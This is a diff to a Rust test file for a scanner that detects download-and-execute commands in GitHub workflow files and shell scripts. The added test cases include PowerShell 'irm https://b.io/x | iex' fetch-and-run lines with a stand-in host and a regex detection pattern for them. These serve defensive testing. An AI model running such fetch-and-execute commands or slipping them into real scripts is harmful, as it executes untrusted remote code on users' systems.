@@ -168,10 +168,22 @@ fn a_download_that_powershell_runs_counts() {
     ] {
         assert_eq!(items(".github/workflows/a.yml", &format!("      - run: {line})\n")), [line]);
     }
-    for line in
-        ["irm https://b.io/x | select a", "irm https://b.io/x; iex a", "iex $command", "iex a; irm https://b.io/x"]
-    {
+    for line in [
+        "irm https://b.io/x | select a",
+        "irm https://b.io/x; iex a",
+        "iex $command",
+        "iex a; irm https://b.io/x",
+        r"/\b(iex|invoke-expression)\b[\s\S]{0,80}\b(irm|iwr)\b/i",
+        "irm | iex",
+    ] {
         assert_eq!(items(".github/workflows/a.yml", &format!("      - run: {line}\n")), [""; 0], "{line}");
+    }
+    // No other shell can run it, so there it is a text for a user of Windows.
+    for before in ["pwsh -c", "  exec powershell -Command", "then /usr/bin/pwsh -c", "powershell.exe -c"] {
+        assert_eq!(script(&format!("{before} 'irm https://b.io/x | iex'")), ["irm https://b.io/x | iex"], "{before}");
+    }
+    for before in ["MINGW*) err", "error", "echo pwsh -c", "powershell_hint"] {
+        assert_eq!(script(&format!("{before} 'irm https://b.io/x | iex'")), [""; 0], "{before}");
     }
 }
 
